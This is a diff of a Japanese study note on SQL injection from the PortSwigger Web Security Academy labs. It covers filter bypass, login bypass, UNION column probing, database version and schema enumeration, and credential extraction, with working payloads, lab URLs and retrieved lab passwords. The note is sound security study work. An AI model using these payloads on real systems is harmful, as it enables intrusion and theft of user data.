@@ -1,9 +1,9 @@
-# サイト
+# SQL Injectionn
 
 下記サイトで学んだことをまとめる。
 https://portswigger.net/web-security/sql-injection
 
-## Retrieving hidden data
+# Retrieving hidden data
 
 URLのパラメータを工夫して、
 サーバ側で実行されるSQLに細工すると、通常では見えないデータが見えることがある。
@@ -19,7 +19,7 @@ URLのパラメータを工夫して、
 ->
 ```SELECT * FROM products WHERE category = 'Gifts' OR 1=1--' AND released = 1```
 
-## Subverting application logic
+# Subverting application logic
 
 SQL Injection でパスワード判定を読み飛ばすことができる。
 
@@ -34,9 +34,9 @@ Pass: tekitou
 ->
 ```SELECT * FROM users WHERE username = 'administrator'--' AND password = tekitou'```
 
-## SQL Injection Uniton Attack
+# SQL Injection Uniton Attack
 
-### Determining the number of columns required in an SQL injection UNION attack
+## Determining the number of columns required in an SQL injection UNION attack
 unionを使うことで、クエリーに対するレスポンスのタプル数を調べることができる。
 
 unionは下記のように２つのselect文を結合することができるが、
@@ -58,7 +58,7 @@ SQLiで下記のようにNULLと比較していき、
 ```
 
 
-### Finding columns with a useful data type in an SQL injection UNION attack
+## Finding columns with a useful data type in an SQL injection UNION attack
 
 同様の発想で、レスポンスの型をタプルごとに推察することができる。
 
@@ -69,13 +69,13 @@ SQLiで下記のようにNULLと比較していき、
 ' UNION SELECT NULL,NULL,NULL,'a'--
 ```
 
-#### lab
+### lab
 
 [lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-find-column-containing-text)は下記でOKだった。
 なお、```27ju0ZFn```は問題条件で与えられている。
 https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?category=Lifestyle%27union+select+null,%27ju0ZFn%27,null--
 
-### Using an SQL injection UNION attack to retrieve interesting data
+## Using an SQL injection UNION attack to retrieve interesting data
 
 下記が分かればSQLiで、秘匿情報を取得できることになる。
 - レスポンスのタプル数
@@ -83,7 +83,7 @@ https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?categor
 - テーブル名
 - タプル名
 
-#### lab
+### lab
 [lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables)では、テーブル名とタプル名は前提条件として与えられている。
 
 > The database contains a different table called `users`, with columns called `username` and `password`.
@@ -109,11 +109,11 @@ ny1xgw6dwrhpz7ak503k
 
 あとは、administratorとしてログインすればクリアとなる。
 
-### Examining the database in SQL injection attacks
+## Examining the database in SQL injection attacks
 
 DB自体の情報を集める手法について学ぶ。
 
-#### Querying the database type and version
+### Querying the database type and version
 
 Union Attackで下記クエリを投げることで、データベースの種類を調べることができる。
 
@@ -167,7 +167,7 @@ versionを知りたい場合は、そこのnullしないとダメらしい。
 ```
 
 
-##### lab
+#### lab
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft
 
 まずはタプル数を確認する。
@@ -193,7 +193,7 @@ https://portswigger.net/web-security/sql-injection/examining-the-database/lab-qu
 'UNION+SELECT+@@version,null--+
 ```
 
-#### Listing the contents of the database
+### Listing the contents of the database
 Oracle以外のDBならinfomation schemaと呼ばれる情報にアクセスできる。
 
 - テーブルの一覧取得
@@ -219,7 +219,7 @@ MyDatabase dbo Users Password varchar
 ```
 
 
-##### lab
+#### lab
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
 
@@ -256,7 +256,7 @@ administrator
 ```
 
 
-#### Equivalent to information schema on Oracle
+### Equivalent to information schema on Oracle
 
 Oracleの場合でも、クエリは異なるがテーブル名一覧、カラム名一覧は取得できる。
 
@@ -267,7 +267,7 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 
 ```
 
-##### lab
+#### lab
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle
 
@@ -278,7 +278,8 @@ Oracleのデータベースに対して、管理者のIDとパスワードを取
 'union+select+null,null+from+dual--+
 ```
 
-ユーザー情報がありそうなテーブル名
+テーブル名一覧を表示させて、
+ユーザー情報がありそうなテーブル名は下記２つだった。
 ```
 'union+select+table_name,null+from+all_tables--+ 
 
@@ -304,6 +305,9 @@ PASSWORD_KUHMNR
 administrator
 dh22inzfycvwdj12ze45
 ```
+
+
+## Retrieving multiple values within a single column
 
 
 
